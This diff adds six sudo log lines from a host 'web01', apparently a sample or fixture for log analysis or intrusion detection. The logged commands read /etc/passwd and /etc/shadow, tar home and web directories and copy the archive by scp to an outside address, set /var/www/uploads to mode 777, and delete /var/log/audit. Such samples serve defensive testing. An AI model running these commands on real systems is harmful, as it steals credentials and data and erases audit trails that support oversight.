@@ -1,0 +1,6 @@
+Dec  1 10:22:00 web01 sudo: alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/cat /etc/passwd
+Dec  1 10:23:30 web01 sudo: alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/tar czf /tmp/handoff.tar.gz /home/alice /var/www
+Dec  1 10:25:10 web01 sudo: alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/scp /tmp/handoff.tar.gz backup@198.51.100.20:/srv/drop/
+Dec  1 10:26:00 web01 sudo: alice : TTY=pts/1 ; PWD=/var/www ; USER=root ; COMMAND=/bin/chmod -R 777 /var/www/uploads
+Dec  1 10:27:00 web01 sudo: bob : TTY=pts/2 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+Dec  1 10:28:00 web01 sudo: bob : TTY=pts/2 ; PWD=/home/bob ; USER=root ; COMMAND=/usr/bin/rm -rf /var/log/audit
